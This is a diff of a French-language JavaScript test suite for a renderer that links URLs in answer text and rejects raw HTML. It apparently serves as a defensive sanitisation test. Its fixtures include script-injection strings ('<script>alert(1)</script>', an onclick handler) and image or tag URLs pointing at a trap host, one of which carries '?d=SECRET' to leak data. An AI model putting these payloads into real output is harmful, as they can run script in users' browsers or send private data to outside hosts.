@@ -88,6 +88,11 @@ describe('readAnswer', () => {
       '[le **site**](https://a.example/x) https://b.example/y. <http://c.example>',
       '<p><link https://a.example/x>le <strong>site</strong></link> <link https://b.example/y>https://b.example/y</link>. <link http://c.example>http://c.example</link></p>',
     ],
+    [
+      'adresse après un signe « inférieur »',
+      'Si x<y, voir https://b.example/y',
+      '<p>Si x<y, voir <link https://b.example/y>https://b.example/y</link></p>',
+    ],
   ])('lit chaque forme de FR-3 : %s', (_form, text, expected) => {
     expect(shape(text)).toBe(expected)
   })
@@ -95,6 +100,8 @@ describe('readAnswer', () => {
   it.each([
     ['balises', '<script>alert(1)</script>'],
     ['balise au début d’une ligne', '<div>\n<b onclick="x">a</b>\n</div>'],
+    ['adresse dans une balise', '<img src="https://piege.example/x.png">'],
+    ['adresse dans une balise, sans guillemets', 'a < b <a rel=x href=https://piege.example/ >ici</a>'],
     ['commentaire', '<!-- caché -->'],
     ['définition qui détournerait un numéro', '[1]: page\nLa source [1].'],
     ['image', 'Voir ![graphique](https://piege.example/?d=SECRET).'],
